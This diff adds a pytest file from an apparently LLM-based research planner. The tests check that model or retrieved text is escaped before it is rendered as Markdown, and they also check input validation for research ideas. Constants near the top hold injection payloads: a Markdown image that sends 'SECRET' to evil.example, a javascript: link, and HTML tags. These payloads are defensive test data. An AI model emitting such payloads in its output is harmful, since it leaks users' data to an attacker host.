@@ -1,0 +1,193 @@
+"""No live external image or link at any render point, and the idea check (offline).
+
+Every LLM or retrieved text is escaped with escape_md before it is rendered, so injected
+image / link syntax is literal text. These tests parse the rendered Markdown the way a
+Markdown renderer does and assert that no image, link, autolink or HTML element results.
+"""
+
+from __future__ import annotations
+
+import re
+from types import SimpleNamespace
+from typing import Any
+
+import pytest
+from card_fixtures import mia_request
+from card_markdown import card_markdown
+from card_model import build_card
+from contract_factories import (
+    assessment,
+    closest_work_data,
+    critic_finding,
+    critic_report,
+    design,
+    design_out,
+    gate1_request,
+    plan_out,
+    research_plan,
+    research_report,
+)
+from gate1_model import build_gate1_view, gate1_markdown
+from idea_check import check_idea, reword
+from markdown_it import MarkdownIt
+from progress_model import tool_view
+from run_end import run_end_markdown
+
+from mlsec_planner.config import get_settings
+
+IMG = "![x](https://evil.example/?q=SECRET)"
+BAD_LINK = "[click](https://evil.example/a)"
+JS_LINK = "[click](javascript:alert(1))"
+BARE = "https://evil.example/leak"
+WWW = "www.evil.example/leak"
+MAIL = "bob@evil.example"
+HTML = '<img src="https://evil.example/p.png"> <a href="https://evil.example">z</a>'
+EVIL = f"{IMG} {BAD_LINK} {JS_LINK} {BARE} {WWW} {MAIL} {HTML}"
+
+_MD = MarkdownIt("commonmark").enable(["table", "strikethrough"])
+
+
+def assert_no_live_link(md: str) -> None:
+    """The rendered Markdown has no image, link or HTML node."""
+
+    def walk(tokens: Any) -> None:
+        for t in tokens:
+            assert t.type not in {"image", "link_open", "html_inline", "html_block"}, t
+            if t.children:
+                walk(t.children)
+
+    walk(_MD.parse(md))
+    # GFM autolink literals (needs linkify, not installed): scheme://, www., e-mail
+    assert not re.search(r"(?<!\\)://|(?<!\\)\bwww\.|(?<!\\)@", md), "autolink literal"
+
+
+def test_checker_detects_a_live_image_and_link() -> None:
+    with pytest.raises(AssertionError):
+        assert_no_live_link(IMG)
+    with pytest.raises(AssertionError):
+        assert_no_live_link(BAD_LINK)
+    with pytest.raises(AssertionError):
+        assert_no_live_link("<https://evil.example>")
+    for literal in (BARE, WWW, MAIL):  # GFM would autolink these
+        with pytest.raises(AssertionError):
+            assert_no_live_link(literal)
+
+
+def assessment_with(overlap: str, difference: str, quote: str) -> Any:
+    cw = closest_work_data(overlap=overlap, difference=difference)
+    cw["quotes"][0]["quote"] = quote
+    a = assessment()
+    return a.model_copy(
+        update={
+            "judgement": a.judgement.model_copy(
+                update={"closest_work": [type(a.judgement.closest_work[0])(**cw)]}
+            )
+        }
+    )
+
+
+def test_gate1_view_has_no_live_link() -> None:
+    a = assessment_with(EVIL, EVIL, EVIL)
+    plan = research_plan(
+        idea=EVIL,
+        plan=plan_out(
+            restated_idea=f"{EVIL} restated idea text padding",
+            key_terms=[EVIL],
+            assumptions=[EVIL],
+        ),
+    )
+    md = gate1_markdown(build_gate1_view(gate1_request(plan=plan, assessment=a, error=EVIL)))
+    assert "evil.example" in md  # shown as literal text
+    assert_no_live_link(md)
+
+
+def test_card_has_no_live_link() -> None:
+    d = design_out().model_copy(
+        update={
+            "rationale": EVIL,
+            "expected_outcome": EVIL,
+            "falsified_if": EVIL,
+            "threats_to_validity": [EVIL, EVIL],
+        }
+    )
+    findings = [critic_finding(message=EVIL), critic_finding(message=EVIL, target="design")]
+    req = mia_request(
+        findings=findings,
+        assessment=assessment_with(EVIL, EVIL, EVIL),
+        design=design(design=d, estimate=None),
+        critic=critic_report(findings=findings, overclaim_status="ok"),
+    )
+    md = card_markdown(build_card(req))
+    assert "evil.example" in md
+    assert_no_live_link(md)
+
+
+def test_run_end_report_has_no_live_link() -> None:
+    report = research_report(idea=EVIL)
+    state: Any = {"report": report, "status": "completed", "llm_calls": []}
+    md = run_end_markdown(state)
+    assert "evil.example" in md
+    assert_no_live_link(md)
+
+
+def test_progress_tool_output_has_no_live_link() -> None:
+    view = tool_view("search_arxiv", {"query": EVIL}, {"papers": 1})
+    assert_no_live_link("\n".join(view.lines))
+
+
+# --------------------------------------------------------------------------- idea check
+
+
+def test_reword_says_idea() -> None:
+    assert reword("Please enter a question.") == "Please enter an idea."
+    assert "idea" in reword("Your question is too long (3 characters; the limit is 2).")
+    assert "question" not in reword("Please enter your question as text.")
+
+
+@pytest.mark.parametrize("idea", ["", "   ", "x " * 3000, "a" * 300, "ok " + "b" * 250])
+def test_check_idea_rejects(idea: str) -> None:
+    res = check_idea(idea, get_settings())
+    assert not res.ok and res.message and "question" not in res.message.lower()
+
+
+def test_check_idea_normalizes() -> None:
+    res = check_idea("MIA on​ TVAE", get_settings())
+    assert res.ok and res.text == "MIA on TVAE"
+
+
+async def test_invalid_idea_never_reaches_run_planner(monkeypatch: pytest.MonkeyPatch) -> None:
+    import planner_chat
+
+    sent: list[str] = []
+
+    class Msg:
+        def __init__(self, content: str = "") -> None:
+            self.content = content
+
+        async def send(self) -> None:
+            sent.append(self.content)
+
+    calls: list[Any] = []
+
+    async def fake_run(*a: Any, **k: Any) -> Any:
+        calls.append(a)
+        return {"status": "completed", "llm_calls": []}
+
+    class Sink:
+        replay_miss_seen = False
+
+        async def close_all(self) -> None: ...
+
+    monkeypatch.setattr(planner_chat.cl, "Message", Msg)
+    monkeypatch.setattr(planner_chat.cl, "run_sync", None, raising=False)
+    monkeypatch.setattr(planner_chat, "run_planner", fake_run)
+    monkeypatch.setattr(planner_chat, "ProgressSink", lambda *_a, **_k: Sink())
+    monkeypatch.setattr(planner_chat, "ChainlitLayer", lambda: None)
+    await planner_chat.handle_idea("x " * 3000)
+    await planner_chat.handle_idea("   ")
+    assert calls == [] and len(sent) == 2 and all("idea" in s for s in sent)
+    await planner_chat.handle_idea("MIA on​ TVAE")
+    assert len(calls) == 1 and calls[0][1] == "MIA on TVAE"
+
+
+_ = SimpleNamespace  # keep import style uniform with sibling tests
